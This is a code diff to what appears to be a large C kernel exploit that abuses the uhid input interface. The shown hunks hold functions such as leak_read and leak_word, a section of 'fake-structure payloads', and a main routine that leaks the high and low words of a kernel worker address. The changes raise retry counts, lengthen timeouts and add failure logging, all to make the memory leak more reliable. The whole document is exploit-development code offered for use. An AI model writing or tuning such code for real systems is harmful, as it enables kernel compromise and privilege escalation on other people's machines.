@@ -1671,7 +1671,7 @@ static int leak_read(int uhidfd, int evfd, const unsigned char *payload,
         ;
     if (uhid_input2(uhidfd, payload, inrange) < 0)
         return -1;
-    return read_msc_serial(evfd, val, 500);
+    return read_msc_serial(evfd, val, 1000);
 }
 
 /* --- fake-structure payloads ----------------------------------------- */
@@ -2072,24 +2072,29 @@ static void anchor_close(struct anchor *a) {
 
 /* Leak one 32-bit word at index `index` from a fresh anchor. */
 static int leak_word(unsigned index, unsigned *val) {
-    for (int attempt = 0; attempt < 4; attempt++) {
+    for (int attempt = 0; attempt < 6; attempt++) {
         struct anchor a = { .fd = -1, .evfd = -1 };
         int rc = -1;
 
         if (anchor_create(&a, index) < 0) {
+            fprintf(stderr, "[!] anchor create failed idx=%u attempt=%d\n",
+                    index, attempt + 1);
             anchor_close(&a);
             usleep(20000);
             continue;
         }
+        usleep(20000);
         for (int r = 0; r < 3; r++) {
             rc = leak_read(a.fd, a.evfd, NULL, 1, val);
             if (rc == 0)
                 break;
-            usleep(5000);
+            usleep(10000);
         }
         anchor_close(&a);
         if (rc == 0)
             return 0;
+        fprintf(stderr, "[!] leak_word idx=%u attempt=%d timeout\n",
+                index, attempt + 1);
         usleep(10000);
     }
     return -1;
@@ -6144,7 +6149,7 @@ int main(int argc, char **argv) {
     {
         int kal = 0;
 
-        for (int attempt = 0; attempt < 5 && !kal; attempt++) {
+        for (int attempt = 0; attempt < 8 && !kal; attempt++) {
             if (leak_word(IDX_WORKER_LO, &lo) == 0 &&
                 leak_word(IDX_WORKER_HI, &hi) == 0)
                 kal = 1;
